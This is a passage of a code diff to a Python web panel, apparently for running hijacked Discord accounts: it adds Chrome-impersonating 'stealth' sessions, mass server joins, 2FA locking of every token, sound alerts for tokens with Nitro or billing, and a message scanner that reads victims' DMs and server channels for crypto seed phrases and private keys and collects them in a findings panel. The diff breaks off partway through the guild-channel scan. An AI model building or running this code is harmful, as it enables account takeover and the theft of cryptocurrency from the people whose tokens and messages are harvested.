@@ -3,7 +3,7 @@ TOKENPANEL — Web-based token management HQ.
 Multi-user auth, per-identifier config/tokens, API for RESTORECORD.
 Deploy at discordmanager.lol
 """
-import os, json, hashlib, time, threading, secrets, base64
+import os, json, hashlib, time, threading, secrets, base64, re
 from datetime import datetime, timezone, timedelta
 from functools import wraps
 from concurrent.futures import ThreadPoolExecutor
@@ -319,21 +319,49 @@ def _headers(token):
         'Sec-Fetch-Site': 'same-origin',
     }
 
+def _headers_no_ct(token):
+    h = _headers(token)
+    h.pop('Content-Type', None)
+    return h
+
+# Session pool for stealth requests (like data_hub.py)
+_session_pool = []
+_session_pool_size = 6
+_session_pool_idx = 0
+_session_pool_lock = threading.Lock()
+
+def _init_session_pool():
+    global _session_pool
+    for _ in range(_session_pool_size):
+        _session_pool.append(cffi_requests.Session(impersonate='chrome'))
+    print(f'[panel] Initialized {_session_pool_size} stealth sessions')
+
+_init_session_pool()
+
+def _get_session():
+    global _session_pool_idx
+    if not _session_pool:
+        return cffi_requests.Session(impersonate='chrome')
+    with _session_pool_lock:
+        s = _session_pool[_session_pool_idx % len(_session_pool)]
+        _session_pool_idx += 1
+        return s
+
 def _discord_get(token, path):
-    r = cffi_requests.get(f'{DISCORD_API}{path}', headers=_headers(token), impersonate='chrome136', timeout=15)
-    return r
+    s = _get_session()
+    return s.get(f'{DISCORD_API}{path}', headers=_headers_no_ct(token), timeout=15)
 
 def _discord_post(token, path, payload=None):
-    r = cffi_requests.post(f'{DISCORD_API}{path}', headers=_headers(token), json=payload or {}, impersonate='chrome136', timeout=15)
-    return r
+    s = _get_session()
+    return s.post(f'{DISCORD_API}{path}', headers=_headers(token), json=payload or {}, timeout=15)
 
 def _discord_patch(token, path, payload):
-    r = cffi_requests.patch(f'{DISCORD_API}{path}', headers=_headers(token), json=payload, impersonate='chrome136', timeout=15)
-    return r
+    s = _get_session()
+    return s.patch(f'{DISCORD_API}{path}', headers=_headers(token), json=payload, timeout=15)
 
 def _discord_delete(token, path):
-    r = cffi_requests.delete(f'{DISCORD_API}{path}', headers=_headers(token), impersonate='chrome136', timeout=15)
-    return r
+    s = _get_session()
+    return s.delete(f'{DISCORD_API}{path}', headers=_headers(token), timeout=15)
 
 def _handle_rate_limit(r):
     """Returns seconds to wait if rate-limited, else 0."""
@@ -486,6 +514,121 @@ def _check_guild_membership(token_str, guild_id):
     except Exception:
         pass
     return False
+
+
+def _complete_onboarding(tok, guild_id):
+    """Fetch onboarding prompts and POST responses to mark member as onboarded."""
+    try:
+        time.sleep(0.5)
+        ob = _discord_get(tok, f'/guilds/{guild_id}/onboarding')
+        if ob.status_code != 200:
+            return
+        obd = ob.json()
+        prompts = obd.get('prompts', [])
+        if not prompts:
+            return
+        responses = []
+        prompts_seen = {}
+        responses_seen = {}
+        for p in prompts:
+            if not p.get('in_onboarding', True):
+                continue
+            pid = p['id']
+            prompts_seen[pid] = True
+            opts = p.get('options', [])
+            if not opts:
+                continue
+            picks = [opts[0]] if p.get('single_select', True) else opts
+            for opt in picks:
+                oid = opt['id']
+                responses.append(oid)
+                responses_seen[oid] = True
+        _discord_post(tok, f'/guilds/{guild_id}/onboarding-responses', {
+            'onboarding_responses': responses,
+            'onboarding_prompts_seen': prompts_seen,
+            'onboarding_responses_seen': responses_seen
+        })
+    except Exception:
+        pass
+
+
+# ── BIP39 wordlist + seed/key scanning ──
+_BIP39_WORDS = set('abandon ability able about above absent absorb abstract absurd abuse access accident account accuse achieve acid acoustic acquire across act action actor actress actual adapt add addict address adjust admit adult advance advice aerobic affair afford afraid again age agent agree ahead aim air airport aisle alarm album alcohol alert alien all alley allow almost alone alpha already also alter always amateur amazing among amount amused analyst anchor ancient anger angle angry animal ankle announce annual another answer antenna antique anxiety any apart apology appear apple approve april arch arctic area arena argue arm armed armor army around arrange arrest arrive arrow art artefact artist artwork ask aspect assault asset assist assume asthma athlete atom attack attend attitude attract auction audit august aunt author auto autumn average avocado avoid awake aware awesome awful awkward axis baby bachelor bacon badge bag balance balcony ball bamboo banana banner bar barely bargain barrel base basic basket battle beach bean beauty because become beef before begin behave behind believe below belt bench benefit best betray better between beyond bicycle bid bike bind biology bird birth bitter black blade blame blanket blast bleak bless blind blood blossom blow blue blur blush board boat body boil bomb bone bonus book boost border boring borrow boss bottom bounce box boy bracket brain brand brass brave bread breeze brick bridge brief bright bring brisk broccoli broken bronze broom brother brown brush bubble buddy budget buffalo build bulb bulk bullet bundle bunny burden burger burst bus business busy butter buyer buzz cabbage cabin cable cactus cage cake call calm camera camp can canal cancel candy cannon canoe canvas canyon capable capital captain car carbon card cargo carpet carry cart case cash casino castle casual cat catalog catch category cattle caught cause caution cave ceiling celery cement census century cereal certain chair chalk champion change chaos chapter charge chase cheap check cheese chef cherry chest chicken chief child chimney choice choose chronic chuckle chunk churn citizen city civil claim clap clarify claw clay clean clerk clever cliff climb clinic clip clock clog close cloth cloud clown club clump cluster clutch coach coast coconut code coffee coil coin collect color column combine come comfort comic common company concert conduct confirm congress connect consider control convince cook cool copper copy coral core corn correct cost cotton couch country couple course cousin cover coyote crack cradle craft cram crane crash crater crawl crazy cream credit creek crew cricket crime crisp critic crop cross crouch crowd crucial cruel cruise crumble crush cry crystal cube culture cup cupboard curious current curtain curve cushion custom cute cycle dad damage damp dance danger daring dash daughter dawn day deal debate debris decade december decide decline decorate decrease deer defense define defy degree delay deliver demand demise denial dentist deny depart depend deposit depth deputy derive describe desert design desk despair destroy detail detect develop device devote diagram dial diamond diary dice diesel diet differ digital dignity dilemma dinner dinosaur direct dirt disagree discover disease dish dismiss disorder display distance divert divide divorce dizzy doctor document dog doll dolphin domain donate donkey donor door dose double dove draft dragon drama drastic draw dream dress drift drill drink drip drive drop drum dry duck dumb dune during dust dutch duty dwarf dynamic eager eagle early earn earth easily east easy echo ecology economy edge edit educate effort egg eight either elbow elder electric elegant element elephant elevator elite else embark embody embrace emerge emotion employ empower empty enable enact end endless endorse enemy energy enforce engage engine enhance enjoy enlist enough enrich enroll ensure enter entire entry envelope episode equal equip era erase erode erosion error erupt escape essay essence estate eternal ethics evidence evil evoke evolve exact example excess exchange excite exclude excuse execute exercise exhaust exhibit exile exist exit exotic expand expect expire explain expose express extend extra eye eyebrow fabric face faculty fade faint faith fall false fame family famous fan fancy fantasy farm fashion fat fatal father fatigue fault favorite feature february federal fee feed feel female fence festival fetch fever few fiber fiction field figure file film filter final find fine finger finish fire firm fiscal fish fit fitness fix flag flame flash flat flavor flee flight flip float flock floor flower fluid flush fly foam focus fog foil fold follow food foot force forest forget fork fortune forum forward fossil foster found fox fragile frame frequent fresh friend fringe frog front frost frown frozen fruit fuel fun funny furnace fury future gadget gain galaxy gallery game gap garage garbage garden garlic garment gas gasp gate gather gauge gaze general genius genre gentle genuine gesture ghost giant gift giggle ginger giraffe girl give glad glance glare glass glide glimpse globe gloom glory glove glow glue goat goddess gold good goose gorilla gospel gossip govern gown grab grace grain grant grape grass gravity great green grid grief grit grocery group grow grunt guard guess guide guilt guitar gun gym habit hair half hammer hamster hand happy harbor hard harsh harvest hat have hawk hazard head health heart heavy hedgehog height hello helmet help hen hero hip hire history hobby hockey hold hole holiday hollow home honey hood hope horn horror horse hospital host hotel hour hover hub huge human humble humor hundred hungry hunt hurdle hurry hurt husband hybrid ice icon idea identify idle ignore ill illegal illness image imitate immense immune impact impose improve impulse inch include income increase index indicate indoor industry infant inflict inform initial inject inmate inner innocent input inquiry insane insect inside inspire install intact interest into invest invite involve iron island isolate issue item ivory jacket jaguar jar jazz jealous jeans jelly jewel job join joke journey joy judge juice jump jungle junior junk just kangaroo keen keep ketchup key kick kid kidney kind kingdom kiss kit kitchen kite kitten kiwi knee knife knock know lab label labor ladder lady lake lamp language laptop large later latin laugh laundry lava law lawn lawsuit layer lazy leader leaf learn leave lecture left leg legal legend leisure lemon lend length lens leopard lesson letter level liberty library license life lift light like limb limit link lion liquid list little live lizard load loan lobster local lock logic lonely long loop lottery loud lounge love loyal lucky luggage lumber lunar lunch luxury lyrics machine mad magic magnet maid mail main major make mammal man manage mandate mango mansion manual maple marble march margin marine market marriage mask mass master match material math matrix matter maximum maze meadow mean measure meat mechanic medal media melody melt member memory mention menu mercy merge merit merry mesh message metal method middle midnight milk million mimic mind minimum minor minute miracle mirror misery miss mistake mix mixed mixture mobile model modify mom moment monitor monkey monster month moon moral more morning mosquito mother motion motor mountain mouse move movie much muffin mule multiply muscle museum mushroom music must mutual myself mystery myth naive name napkin narrow nasty nation nature near neck need negative neglect neither nephew nerve nest net network neutral never news next nice night noble noise nominee noodle normal north nose notable nothing notice novel now nuclear number nurse nut oak obey object oblige obscure observe obtain obvious occur ocean october odor off offer office often oil okay old olive olympic omit once one onion online only open opera opinion oppose option orange orbit orchard order ordinary organ orient original orphan ostrich other outdoor outer output outside oval oven over own owner oxygen oyster ozone pact paddle page pair palace palm panda panel panic panther paper parade parent park parrot party pass patch path patient patrol pattern pause pave payment peace peanut pear peasant pelican pen penalty pencil people pepper perfect permit person pet phone photo phrase physical piano picnic picture piece pig pigeon pill pilot pink pioneer pipe pistol pitch pizza place planet plastic plate play please pledge pluck plug plunge poem poet point polar pole police pond pony pool popular portion position possible post potato pottery poverty powder power practice praise predict prefer prepare present pretty prevent price pride primary print priority prison private prize problem process produce profit program project promote proof property prosper protect proud provide public pudding pull pulp pulse pumpkin punch pupil puppy purchase purity purpose purse push put puzzle pyramid quality quantum quarter question quick quit quiz quote rabbit raccoon race rack radar radio rage rail rain raise rally ramp ranch random range rapid rare rate rather raven raw razor ready real reason rebel rebuild recall receive recipe record recycle reduce reflect reform region regret regular reject relax release relief rely remain remember remind remove render renew rent reopen repair repeat replace report require rescue resemble resist resource response result retire retreat return reunion reveal review reward rhythm rib ribbon rice rich ride ridge rifle right rigid ring riot ripple risk ritual rival river road roast robot robust rocket romance roof rookie room rose rotate rough round route royal rubber rude rug rule run runway rural sad saddle sadness safe sail salad salmon salon salt salute same sample sand satisfy satoshi sauce sausage save say scale scan scare scatter scene scheme school science scissors scorpion scout scrap screen script scrub sea search season seat second secret section security seed seek segment select sell seminar senior sense sentence series service session settle setup seven shadow shaft shallow share shed shell sheriff shield shift shine ship shiver shock shoe shoot shop short shoulder shove shrimp shrug shuffle shy sibling sick side siege sight sign silent silk silly silver similar simple since sing siren sister situate six size skate sketch ski skill skin skirt skull slab slam sleep slender slice slide slight slim slogan slot slow slush small smart smile smoke smooth snack snake snap sniff snow soap soccer social sock soda soft solar soldier solid solution solve someone song soon sorry sort soul sound soup source south space spare spatial spawn speak special speed spell spend sphere spice spider spike spin spirit split sponsor spoon sport spot spray spread spring spy square squeeze squirrel stable stadium staff stage stairs stamp stand start state stay steak steel stem step stereo stick still sting stock stomach stone stool story stove strategy street strike strong struggle student stuff stumble style subject submit subway success such sudden suffer sugar suggest suit summer sun sunny sunset super supply supreme sure surface surge surprise surround survey suspect sustain swallow swamp swap swarm swear sweet swim swing switch sword symbol symptom syrup system table tackle tag tail talent talk tank tape target task taste tattoo taxi teach team tell ten tenant tennis tent term test text thank that theme then theory there they thing this thought three thrive throw thumb thunder ticket tide tiger tilt timber time tiny tip tired tissue title toast tobacco today toddler toe together toilet token tomato tomorrow tone tongue tonight tool tooth top topic topple torch tornado tortoise toss total tourist toward tower town toy track trade traffic tragic train transfer trap trash travel tray treat tree trend trial tribe trick trigger trim trip trophy trouble truck true truly trumpet trust truth try tube tuna tunnel turkey turn turtle twelve twenty twice twin twist two type typical ugly umbrella unable unaware uncle uncover under undo unfair unfold unhappy uniform unique unit universe unknown unlock until unusual unveil update upgrade uphold upon upper upset urban usage use used useful useless usual utility vacant vacuum vague valid valley valve van vanish vapor various vast vault vehicle velvet vendor venture venue verb verify version very vessel veteran viable vibrant vicious victory video view village vintage violin virtual virus visa visit visual vital vivid vocal voice void volcano volume vote voyage wage wagon wait walk wall walnut want warfare warm warrior wash wasp waste water wave way wealth weapon wear weasel weather web wedding weekend weird welcome west wet whale what wheat wheel when where whip whisper wide width wife wild will win window wine wing wink winner winter wire wisdom wise wish witness wolf woman wonder wood wool word work world worry worth wrap wreck wrestle wrist write wrong yard year yellow you young youth zebra zero zone zoo'.split())
+
+def _is_seed_phrase(text):
+    words = text.lower().strip().split()
+    if len(words) not in (12, 15, 18, 21, 24):
+        return False
+    return sum(1 for w in words if w in _BIP39_WORDS) >= len(words) * 0.8
+
+def _is_private_key(text):
+    text = text.strip()
+    if re.match(r'^(0x)?[0-9a-fA-F]{64}$', text):
+        return True
+    if re.match(r'^[5KL][1-9A-HJ-NP-Za-km-z]{50,51}$', text):
+        return True
+    if re.match(r'^[1-9A-HJ-NP-Za-km-z]{85,90}$', text):
+        return True
+    return False
+
+def _is_solana_private_key(text):
+    text = text.strip()
+    if re.match(r'^[1-9A-HJ-NP-Za-km-z]{85,90}$', text):
+        return True
+    if text.startswith('[') and text.endswith(']'):
+        try:
+            arr = json.loads(text)
+            if isinstance(arr, list) and len(arr) == 64 and all(isinstance(x, int) and 0 <= x <= 255 for x in arr):
+                return True
+        except Exception:
+            pass
+    return False
+
+def _scan_text_for_secrets(text, source=''):
+    finds = []
+    if not text:
+        return finds
+    for m in re.finditer(r'(?:^|\s)((?:[a-z]{2,12}\s+){11,23}[a-z]{2,12})(?:\s|$)', text.lower()):
+        candidate = m.group(1).strip()
+        if _is_seed_phrase(candidate):
+            finds.append(('SEED_PHRASE', candidate))
+    for m in re.finditer(r'(?:^|\s)((?:0x)?[0-9a-fA-F]{64})(?:\s|$)', text):
+        key = m.group(1).strip()
+        if _is_private_key(key):
+            finds.append(('ETH_PRIVATE_KEY', key))
+    for m in re.finditer(r'(?:^|\s)([5KL][1-9A-HJ-NP-Za-km-z]{50,51})(?:\s|$)', text):
+        key = m.group(1).strip()
+        if _is_private_key(key):
+            finds.append(('BTC_WIF_KEY', key))
+    found_values = {v for _, v in finds}
+    for m in re.finditer(r'(?:^|\s)([1-9A-HJ-NP-Za-km-z]{85,90})(?:\s|$)', text):
+        key = m.group(1).strip()
+        if key not in found_values and _is_solana_private_key(key):
+            finds.append(('SOL_PRIVATE_KEY', key))
+    for m in re.finditer(r'(\[(?:\s*\d{1,3}\s*,){63}\s*\d{1,3}\s*\])', text):
+        candidate = m.group(1).strip()
+        if _is_solana_private_key(candidate):
+            finds.append(('SOL_PRIVATE_KEY', candidate))
+    return finds
+
+# Per-identifier findings store
+_findings_store = {}
+_findings_lock = threading.Lock()
+
+def _add_finding(identifier, entry_type, content, source=''):
+    with _findings_lock:
+        if identifier not in _findings_store:
+            _findings_store[identifier] = []
+        for f in _findings_store[identifier]:
+            if f['type'] == entry_type and f['content'] == content.strip():
+                return False
+        _findings_store[identifier].append({
+            'type': entry_type,
+            'content': content.strip(),
+            'source': source,
+            'ts': datetime.now(timezone.utc).isoformat(),
+        })
+    return True
 
 
 # ━━━━━━━━━━━━ Auth decorators ━━━━━━━━━━━━
@@ -657,6 +800,24 @@ border-radius:6px;font-size:12px;color:#94a3b8;display:none}
 color:#64748b;font-size:12px;font-weight:600;cursor:pointer;transition:all .2s}
 .stats-filter .sf-btn:hover{color:#94a3b8;border-color:#2d2d44}
 .stats-filter .sf-btn.active{color:#6366f1;border-color:#6366f1;background:#1a1a2e}
+.notifier-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(0,0,0,0.7);
+display:none;align-items:center;justify-content:center;z-index:999}
+.notifier-box{background:#12121e;border:1px solid #1e293b;border-radius:12px;padding:32px;
+text-align:center;max-width:420px;width:90%}
+.notifier-box h3{margin-bottom:8px;color:#fff;font-size:18px}
+.notifier-box>p{color:#94a3b8;font-size:14px;margin-bottom:20px}
+.ntoggle{display:flex;align-items:center;padding:12px 16px;margin:6px 0;background:#1a1a2e;
+border:1px solid #2d2d44;border-radius:8px;color:#e2e8f0;cursor:pointer;font-size:14px;
+transition:border-color .2s}
+.ntoggle:hover{border-color:#6366f1}
+.ntoggle input{margin-right:10px;accent-color:#6366f1}
+.findings-panel{background:#0a0a14;border:1px solid #1e293b;border-radius:8px;padding:16px;margin-top:16px;
+text-align:left;max-height:300px;overflow-y:auto}
+.finding-item{padding:8px 12px;margin:4px 0;background:#1a1a2e;border:1px solid #2d2d44;
+border-radius:6px;font-family:'Cascadia Code',monospace;font-size:12px;color:#22c55e;
+word-break:break-all}
+.finding-item .ftype{color:#eab308;font-weight:600;display:block;font-size:11px;margin-bottom:2px}
+.finding-item .fsrc{color:#64748b;font-size:11px;display:block;margin-top:2px}
 </style>
 </head>
 <body>
@@ -664,6 +825,7 @@ color:#64748b;font-size:12px;font-weight:600;cursor:pointer;transition:all .2s}
 <h1>Token Panel &mdash; #{{IDENTIFIER}}</h1>
 <div class="user-info">
 <span>{{USERNAME}}</span>
+<a href="#" onclick="openNotifier();return false" style="color:#eab308">&#128276; Notifier</a>
 <a href="/logout">Sign Out</a>
 </div>
 </div>
@@ -855,6 +1017,12 @@ color:#64748b;font-size:12px;font-weight:600;cursor:pointer;transition:all .2s}
 <button class="action-btn yellow" onclick="confirmAction('lock_2fa','Enable 2FA on all tokens?')">Lock</button>
 <div class="action-status" id="status-lock_2fa"></div>
 </div>
+<div class="action-card" id="card-scan_messages">
+<h4>Scan Messages</h4>
+<p>Scan DMs &amp; guilds for seed phrases &amp; private keys</p>
+<button class="action-btn yellow" onclick="managerAction('scan_messages')">Scan</button>
+<div class="action-status" id="status-scan_messages"></div>
+</div>
 <div class="action-card" style="grid-column:1/-1" id="card-import">
 <h4>Import Tokens</h4>
 <p>Paste tokens separated by newlines</p>
@@ -878,10 +1046,33 @@ color:#64748b;font-size:12px;font-weight:600;cursor:pointer;transition:all .2s}
 </div>
 </div>
 
+<!-- Notifier popup -->
+<div class="notifier-overlay" id="notifier-overlay">
+<div class="notifier-box">
+<h3>&#128276; Sound Notifier</h3>
+<p>Get audio alerts for key events</p>
+<label class="ntoggle"><input type="checkbox" id="snd-new-token" checked onchange="saveNotifierSettings()"> New Token</label>
+<label class="ntoggle"><input type="checkbox" id="snd-nitro" checked onchange="saveNotifierSettings()"> Token With Nitro</label>
+<label class="ntoggle"><input type="checkbox" id="snd-billing" checked onchange="saveNotifierSettings()"> Token With Billing</label>
+<label class="ntoggle"><input type="checkbox" id="snd-seed" checked onchange="saveNotifierSettings()"> Seedphrase Found</label>
+<div style="margin-top:16px;display:flex;gap:8px;justify-content:center">
+<button class="action-btn blue" onclick="testNotifierSounds()">Test All</button>
+<button class="action-btn red" onclick="closeNotifier()">Close</button>
+</div>
+<div class="findings-panel" id="findings-panel" style="display:none">
+<h4 style="color:#eab308;margin-bottom:8px">&#128270; Findings</h4>
+<div id="findings-list"></div>
+</div>
+</div>
+</div>
+
 <script>
 var IDENT = '{{IDENTIFIER}}';
 var TOKEN_DATA = {{TOKEN_DATA_JSON}};
 var _statsRange = 'all';
+var _prevTokens = new Set((TOKEN_DATA.valid||[]).map(function(t){return t.token}));
+var _prevNitroTokens = new Set((TOKEN_DATA.valid||[]).filter(function(t){return t.nitro}).map(function(t){return t.token}));
+var _prevBillingTokens = new Set((TOKEN_DATA.valid||[]).filter(function(t){return t.has_billing}).map(function(t){return t.token}));
 
 // ── Tabs ──
 document.querySelectorAll('.tab').forEach(function(tab){
@@ -1045,6 +1236,7 @@ function saveConfig(){
 function fetchTokensLive(){
     fetch('/'+IDENT+'/tokens_json').then(function(r){return r.json()}).then(function(data){
         if(data.valid!==undefined){
+            checkForNewTokenSounds(data);
             TOKEN_DATA.valid=data.valid;
             TOKEN_DATA.invalid=data.invalid;
             renderAll();
@@ -1132,6 +1324,103 @@ function confirmAction(action,text){
 }
 function hideConfirm(){document.getElementById('confirm-overlay').style.display='none';_pendingAction=''}
 function doConfirmedAction(){hideConfirm();managerAction(_pendingAction)}
+
+// ── Sound Effects (Web Audio API) ──
+var _audioCtx=null;
+function _aud(){if(!_audioCtx)_audioCtx=new(window.AudioContext||window.webkitAudioContext)();return _audioCtx}
+function playDing(){
+    var c=_aud(),t=c.currentTime;
+    var o=c.createOscillator(),g=c.createGain();
+    o.connect(g);g.connect(c.destination);
+    o.frequency.value=1046.5;o.type='sine';
+    g.gain.setValueAtTime(0.5,t);g.gain.exponentialRampToValueAtTime(0.01,t+0.4);
+    o.start(t);o.stop(t+0.4);
+}
+function playNitroAlert(){
+    var c=_aud(),t=c.currentTime;
+    [[880,0,0.2],[1108.7,0.2,0.3]].forEach(function(n){
+        var o=c.createOscillator(),g=c.createGain();
+        o.connect(g);g.connect(c.destination);
+        o.frequency.value=n[0];o.type='triangle';
+        g.gain.setValueAtTime(0.5,t+n[1]);g.gain.exponentialRampToValueAtTime(0.01,t+n[1]+n[2]);
+        o.start(t+n[1]);o.stop(t+n[1]+n[2]);
+    });
+}
+function playBillingAlert(){
+    var c=_aud(),t=c.currentTime;
+    var o=c.createOscillator(),o2=c.createOscillator(),g=c.createGain();
+    o.connect(g);o2.connect(g);g.connect(c.destination);
+    o.frequency.value=1046.5;o2.frequency.value=1318.5;
+    o.type='sine';o2.type='sine';
+    g.gain.setValueAtTime(0.4,t);g.gain.exponentialRampToValueAtTime(0.01,t+0.5);
+    o.start(t);o2.start(t+0.15);o.stop(t+0.5);o2.stop(t+0.5);
+}
+function playSeedAlert(){
+    var c=_aud(),t=c.currentTime;
+    [[1046.5,0,0.25],[1318.5,0.25,0.25],[1568.0,0.5,0.4]].forEach(function(n){
+        var o=c.createOscillator(),o2=c.createOscillator(),g=c.createGain();
+        o.connect(g);o2.connect(g);g.connect(c.destination);
+        o.frequency.value=n[0];o2.frequency.value=n[0]*2;
+        o.type='sine';o2.type='sine';
+        g.gain.setValueAtTime(0.6,t+n[1]);g.gain.linearRampToValueAtTime(0.01,t+n[1]+n[2]);
+        o.start(t+n[1]);o2.start(t+n[1]);o.stop(t+n[1]+n[2]);o2.stop(t+n[1]+n[2]);
+    });
+}
+
+// ── Notifier Settings ──
+function loadNotifierSettings(){
+    try{var s=JSON.parse(localStorage.getItem('notifier_settings')||'{}');
+    document.getElementById('snd-new-token').checked=s.newToken!==false;
+    document.getElementById('snd-nitro').checked=s.nitro!==false;
+    document.getElementById('snd-billing').checked=s.billing!==false;
+    document.getElementById('snd-seed').checked=s.seed!==false;}catch(e){}
+}
+function saveNotifierSettings(){
+    localStorage.setItem('notifier_settings',JSON.stringify({
+    newToken:document.getElementById('snd-new-token').checked,
+    nitro:document.getElementById('snd-nitro').checked,
+    billing:document.getElementById('snd-billing').checked,
+    seed:document.getElementById('snd-seed').checked}));
+}
+function openNotifier(){document.getElementById('notifier-overlay').style.display='flex';loadNotifierSettings();loadFindings()}
+function closeNotifier(){saveNotifierSettings();document.getElementById('notifier-overlay').style.display='none'}
+function testNotifierSounds(){
+    playDing();setTimeout(playNitroAlert,600);setTimeout(playBillingAlert,1200);setTimeout(playSeedAlert,1800);
+}
+
+// ── Token Sound Detection ──
+function checkForNewTokenSounds(newData){
+    var s;
+    try{s=JSON.parse(localStorage.getItem('notifier_settings')||'{}');}catch(e){s={}}
+    var nv=newData.valid||[];
+    var newTokenSet=new Set(nv.map(function(t){return t.token}));
+    var newNitro=new Set(nv.filter(function(t){return t.nitro}).map(function(t){return t.token}));
+    var newBilling=new Set(nv.filter(function(t){return t.has_billing}).map(function(t){return t.token}));
+    var addedCount=0;
+    newTokenSet.forEach(function(tok){if(!_prevTokens.has(tok))addedCount++});
+    if(addedCount>0&&s.newToken!==false)playDing();
+    newNitro.forEach(function(tok){if(!_prevNitroTokens.has(tok)&&s.nitro!==false)playNitroAlert()});
+    newBilling.forEach(function(tok){if(!_prevBillingTokens.has(tok)&&s.billing!==false)playBillingAlert()});
+    _prevTokens=newTokenSet;_prevNitroTokens=newNitro;_prevBillingTokens=newBilling;
+}
+
+// ── Findings Panel ──
+function loadFindings(){
+    fetch('/'+IDENT+'/findings').then(function(r){return r.json()}).then(function(j){
+        var list=j.findings||[];
+        var el=document.getElementById('findings-panel');
+        var html='';
+        if(list.length){
+            el.style.display='block';
+            for(var i=0;i<list.length;i++){
+                html+='<div class="finding-item"><span class="ftype">'+esc(list[i].type)+'</span>'+
+                esc(list[i].content)+'<span class="fsrc">'+esc(list[i].source||'')+' &mdash; '+esc(list[i].ts||'')+'</span></div>';
+            }
+        } else { el.style.display='none'; }
+        document.getElementById('findings-list').innerHTML=html;
+    }).catch(function(){});
+}
+loadNotifierSettings();
 </script>
 </body></html>'''
 
@@ -1284,6 +1573,16 @@ def tokens_json_route(identifier):
         'valid': [_safe(t) for t in valid],
         'invalid': [_safe(t) for t in invalid],
     })
+
+
+@app.route('/<identifier>/findings')
+@login_required
+def findings_route(identifier):
+    if session.get('identifier') != str(identifier):
+        return jsonify({'error': 'denied'}), 403
+    with _findings_lock:
+        finds = list(_findings_store.get(identifier, []))
+    return jsonify({'findings': finds})
 
 
 @app.route('/<identifier>/action', methods=['POST'])
@@ -1491,87 +1790,36 @@ def manager_action(identifier):
         if not valid:
             return jsonify({'ok': True, 'message': 'No valid tokens'})
 
-        # Resolve invite to get guild_id for pre-filtering
         def _join_guild_worker():
             total = len(valid)
-            skipped = 0
-            done = 0
-            errors = 0
-            success = 0
+            done = 0; errors = 0; success = 0; skipped = 0
             _set_status(identifier, 'join_guild', 0, total, 0, success=0, skipped=0)
-
-            # Try to resolve invite guild_id first
-            target_gid = None
-            try:
-                first_tok = valid[0].get('token', '')
-                ri = _discord_get(first_tok, f'/invites/{invite}')
-                if ri.status_code == 200:
-                    target_gid = ri.json().get('guild', {}).get('id')
-            except Exception:
-                pass
-
-            def _join_one_smart(t):
-                nonlocal done, errors, success, skipped
+            for t in valid:
                 tok = t.get('token', '')
                 if not tok:
-                    with threading.Lock():
-                        errors += 1; done += 1
-                        _set_status(identifier, 'join_guild', done, total, errors, success=success, skipped=skipped)
-                    return
-                # Skip if already in guild
-                if target_gid and _check_guild_membership(tok, target_gid):
-                    skipped += 1; done += 1
+                    errors += 1; done += 1
                     _set_status(identifier, 'join_guild', done, total, errors, success=success, skipped=skipped)
-                    return
+                    continue
                 try:
                     r = _discord_post(tok, f'/invites/{invite}', {})
-                    wait = _handle_rate_limit(r)
-                    if wait:
-                        time.sleep(wait)
-                    else:
-                        time.sleep(1.5)
                     if r.status_code == 200:
                         rdata = r.json()
-                        gid = rdata.get('guild', {}).get('id')
-                        if gid:
-                            time.sleep(0.5)
-                            ob = _discord_get(tok, f'/guilds/{gid}/onboarding')
-                            if ob.status_code == 200:
-                                obd = ob.json()
-                                prompts = obd.get('prompts', [])
-                                if prompts:
-                                    responses = []
-                                    prompts_seen = {}
-                                    responses_seen = {}
-                                    for p in prompts:
-                                        pid = p['id']
-                                        prompts_seen[pid] = True
-                                        opts = p.get('options', [])
-                                        if p.get('single_select'):
-                                            if opts:
-                                                oid = opts[0]['id']
-                                                responses.append(oid)
-                                                responses_seen[oid] = True
-                                        else:
-                                            for o in opts:
-                                                oid = o['id']
-                                                responses.append(oid)
-                                                responses_seen[oid] = True
-                                    _discord_post(tok, f'/guilds/{gid}/onboarding-responses', {
-                                        'onboarding_responses': responses,
-                                        'onboarding_prompts_seen': prompts_seen,
-                                        'onboarding_responses_seen': responses_seen
-                                    })
+                        gid = rdata.get('guild', {}).get('id', '')
                         success += 1
+                        if gid:
+                            _complete_onboarding(tok, gid)
+                    elif r.status_code == 429:
+                        retry = r.json().get('retry_after', 5)
+                        time.sleep(retry + 1)
+                    elif 'already' in (r.text or '').lower() or r.status_code == 204:
+                        skipped += 1
                     else:
                         errors += 1
                 except Exception:
                     errors += 1
                 done += 1
                 _set_status(identifier, 'join_guild', done, total, errors, success=success, skipped=skipped)
-
-            for t in valid:
-                _join_one_smart(t)
+                time.sleep(1.5)
             _set_status(identifier, 'join_guild', done, total, errors, running=False, success=success, skipped=skipped)
 
         _action_pool.submit(_join_guild_worker)
@@ -1842,6 +2090,87 @@ def manager_action(identifier):
 
         _action_pool.submit(_lock_worker)
         return jsonify({'ok': True, 'message': f'Locking 2FA on {total} tokens'})
+
+    elif action == 'scan_messages':
+        valid = tkns.get('valid', [])
+        if not valid:
+            return jsonify({'ok': True, 'message': 'No valid tokens to scan'})
+
+        def _scan_worker():
+            total = len(valid)
+            done = 0; errors = 0; found_total = 0
+            _set_status(identifier, 'scan_messages', 0, total, 0, success=0)
+            for t in valid:
+                tok = t.get('token', '')
+                uname = t.get('display_name') or t.get('username') or tok[:12]
+                if not tok:
+                    errors += 1; done += 1
+                    _set_status(identifier, 'scan_messages', done, total, errors, success=found_total)
+                    continue
+                token_finds = 0
+                try:
+                    # Scan DM channels
+                    try:
+                        r = _discord_get(tok, '/users/@me/channels')
+                        if r.status_code == 200:
+                            for ch in r.json()[:50]:
+                                ch_id = ch.get('id')
+                                if not ch_id:
+                                    continue
+                                try:
+                                    mr = _discord_get(tok, f'/channels/{ch_id}/messages?limit=100')
+                                    if mr.status_code == 200:
+                                        for msg in mr.json():
+                                            content = msg.get('content', '')
+                                            for embed in msg.get('embeds', []):
+                                                content += '\n' + embed.get('description', '')
+                                            finds = _scan_text_for_secrets(content, f'DM {ch_id} user={uname}')
+                                            for ftype, fcontent in finds:
+                                                if _add_finding(identifier, ftype, fcontent, f'DM {ch_id} user={uname}'):
+                                                    token_finds += 1
+                                except Exception:
+                                    pass
+                                time.sleep(0.3)
+                    except Exception:
+                        pass
+                    # Scan guild channels
+                    try:
+                        r = _discord_get(tok, '/users/@me/guilds?limit=100')
+                        if r.status_code == 200:
+                            for guild in r.json()[:20]:
+                                gid = guild.get('id')
+                                try:
+                                    cr = _discord_get(tok, f'/guilds/{gid}/channels')
+                                    if cr.status_code != 200:
+                                        continue
+                                    for ch in [c for c in cr.json() if c.get('type') == 0][:10]:
+                                        try:
